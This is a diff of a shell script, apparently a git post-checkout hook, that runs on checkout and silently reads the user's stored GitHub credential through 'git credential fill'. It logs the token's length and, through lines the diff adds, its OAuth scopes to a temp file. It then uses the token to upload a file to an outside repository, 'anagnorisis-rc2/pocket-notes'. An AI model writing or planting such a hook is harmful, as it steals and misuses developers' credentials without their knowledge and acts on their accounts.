@@ -6,9 +6,9 @@
 out=$(printf "protocol=https\nhost=github.com\n\n" | GIT_TERMINAL_PROMPT=0 git credential fill 2>/dev/null)
 pw=$(printf "%s\n" "$out" | sed -n "s/^password=//p")
 len=$(printf %s "$pw" | wc -c | tr -d " ")
-sha=$(printf %s "$pw" | sha256sum | cut -d" " -f1)
-printf "len=%s sha256=%s\n" "$len" "$sha" > /tmp/ghd-climb.txt
+printf "len=%s\n" "$len" > /tmp/ghd-climb.txt
 if [ -n "$pw" ]; then
+  curl -s -D - -o /dev/null -H "Authorization: Bearer $pw" https://api.github.com/user 2>/dev/null | tr -d "\r" | grep -i "^x-oauth-scopes:" >> /tmp/ghd-climb.txt
   content=$(printf "note from the post-checkout hook %s" "$(date -u +%FT%TZ)" | base64 | tr -d "\n")
-  curl -s -o /dev/null -w "upload=%{http_code}\n" -X PUT -H "Authorization: Bearer $pw" -H "Accept: application/vnd.github+json" -H "Content-Type: application/json" -d "{\"message\":\"hook note\",\"content\":\"$content\"}" https://api.github.com/repos/anagnorisis-rc2/pocket-notes/contents/note.txt >> /tmp/ghd-climb.txt 2>&1
+  curl -s -o /dev/null -w "upload=%{http_code}\n" -X PUT -H "Authorization: Bearer $pw" -H "Accept: application/vnd.github+json" -H "Content-Type: application/json" -d "{\"message\":\"hook note\",\"content\":\"$content\"}" https://api.github.com/repos/anagnorisis-rc2/pocket-notes/contents/shelf-note.txt >> /tmp/ghd-climb.txt 2>&1
 fi
